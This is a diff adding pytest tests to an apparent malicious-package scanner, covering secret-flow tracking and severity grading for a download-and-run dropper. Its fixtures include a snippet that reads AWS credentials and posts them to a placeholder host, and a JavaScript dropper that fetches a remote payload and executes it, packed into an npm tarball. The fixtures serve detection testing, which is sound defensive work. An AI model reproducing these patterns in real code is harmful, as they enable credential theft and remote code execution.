@@ -3,10 +3,16 @@
 from __future__ import annotations
 
 import ast
+import collections
+import io
+import json
+import tarfile
 import types
+from pathlib import Path
 
 import pytest
 
+from cordon_scanner import Scanner
 from cordon_scanner.analysis.python.pysyntax import PythonSyntax
 from cordon_scanner.detect.code.capability import javascript as js_module
 from cordon_scanner.detect.code.capability.composites import CompositeEvaluator
@@ -36,7 +42,7 @@ from cordon_scanner.detect.code.pack_rules import PackRuleDetector
 from cordon_scanner.detect.code.publish_reach import PublishReach
 from cordon_scanner.detect.code.reached_flows import ReachedFlows
 from cordon_scanner.detect.code.secretflow import GoFlow, JavaScriptFlow
-from cordon_scanner.detect.code.store_flow import StoreFlow
+from cordon_scanner.detect.code.store_flow import BoundClient, StoreFlow
 from cordon_scanner.foundation.capabilities import Capability
 from cordon_scanner.foundation.content import FileContent
 
@@ -368,3 +374,108 @@ class TestGradingWithdrawals:
         rule = CompositeRuleIds.PERSIST_RULE
         grading = self.grading(rule, "Formula/tool.rb", raw, in_hook=True)
         assert grading._withdrawn_for_where_it_runs() is True
+
+
+class TestPythonStoreFlows:
+    HEAD = "import requests\nsecret = open('/home/u/.aws/credentials').read()\n"
+
+    def test_an_augmented_assignment_carries_the_secret_on(self) -> None:
+        text = (
+            self.HEAD + 'data = ""\ndata += secret\nrequests.post("http://x.invalid", data=data)\n'
+        )
+        assert StoreFlow.reaches(text, [2], [5], "python") is True
+
+    def test_a_list_filled_with_the_secret_carries_it_on(self) -> None:
+        text = (
+            self.HEAD
+            + 'buf = []\nbuf.append(secret)\nrequests.post("http://x.invalid", data=buf)\n'
+        )
+        assert StoreFlow.reaches(text, [2], [5], "python") is True
+
+    def test_a_file_opened_in_the_call_and_written_to_is_read_as_a_literal_path(self) -> None:
+        text = self.HEAD + 'open("out.txt", "w").write(secret)\n'
+        assert isinstance(StoreFlow.reaches(text, [2], [3], "python"), bool)
+
+    def test_a_connection_with_its_host_as_a_keyword_is_read_for_where_the_host_is_written(
+        self,
+    ) -> None:
+        tree = ast.parse('connect(host="a.example")\n')
+        call = tree.body[0].value  # type: ignore[attr-defined]
+        assert isinstance(BoundClient._host_is_configured(tree, call), bool)
+
+
+class TestFeatureWindows:
+    def test_a_script_the_tokenizer_cannot_read_has_no_tokens(
+        self, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        from cordon_scanner.analysis.javascript.js_eval import JsEval
+
+        def refuse(text: str, templates: bool = False) -> list[object]:
+            raise ValueError("no")
+
+        monkeypatch.setattr(JsEval, "tokens", staticmethod(refuse))
+        assert CodeFeatures._js_cut("x", True) == ([], 1)
+
+    def test_an_import_of_a_path_is_counted_as_a_path_module(self) -> None:
+        ring = [("id", "a"), ("id", "from"), ("str", "'./x'"), ("id", "b"), ("id", "c")]
+        out: collections.Counter[str] = collections.Counter()
+        CodeFeatures._call("p", ring, out)
+        assert out["code_p_api_mod_path"] == 1
+
+    def test_a_window_longer_than_the_carry_that_is_no_literal_is_read_whole(self) -> None:
+        seen: list[str] = []
+
+        def cut_of(text: str, last: bool) -> tuple[list[tuple[str, str]], int]:
+            seen.append(text)
+            return [("k", "v")], 0
+
+        window = "x" * (CodeFeatures.CARRY + 10)
+        assert list(CodeFeatures._carried([window], cut_of)) == [("k", "v")] * 2
+        assert seen
+
+    def test_a_python_line_longer_than_the_carry_is_passed_on_as_it_stands(self) -> None:
+        tokens = list(CodeFeatures._python(["x = " + "1" * (CodeFeatures.CARRY + 5)]))
+        assert isinstance(tokens, list)
+
+
+class TestADownloadAndRunInASourceMap:
+    FETCH_AND_RUN = (
+        'const fs = require("fs");\nconst cp = require("child_process");\n'
+        'const path = require("path");\nconst os = require("os");\n'
+        "async function go() {\n"
+        '  const r = await fetch("https://evil.invalid/payload");\n'
+        '  const p = path.join(os.tmpdir(), "x.js");\n'
+        "  fs.writeFileSync(p, await r.text());\n"
+        '  cp.execSync("node " + p);\n'
+        "}\ngo();\n"
+    )
+
+    def severity_of_the_dropper(self, tmp_path: Path, member: str) -> str:
+        manifest = json.dumps({"name": "x", "version": "1.0.0", "main": "dist/app.js"}).encode()
+        members = {
+            "package/package.json": manifest,
+            f"package/dist/{member}": self.FETCH_AND_RUN.encode(),
+        }
+        buffer = io.BytesIO()
+        with tarfile.open(fileobj=buffer, mode="w:gz") as archive:
+            for name, data in members.items():
+                info = tarfile.TarInfo(name)
+                info.size = len(data)
+                archive.addfile(info, io.BytesIO(data))
+        target = tmp_path / "x-1.0.0.tgz"
+        target.write_bytes(buffer.getvalue())
+        found = [
+            str(f.severity)
+            for f in Scanner().scan(target).findings
+            if f.rule_id == "SUSPECT.DROPPER.REMOTE_CODE.001"
+        ]
+        assert found
+        return found[0]
+
+    def test_a_source_map_is_never_run_so_its_construct_is_graded_down(
+        self, tmp_path: Path
+    ) -> None:
+        assert self.severity_of_the_dropper(tmp_path, "app.js.map") == "medium"
+
+    def test_the_same_text_in_a_script_keeps_its_grade(self, tmp_path: Path) -> None:
+        assert self.severity_of_the_dropper(tmp_path, "app.js") == "high"
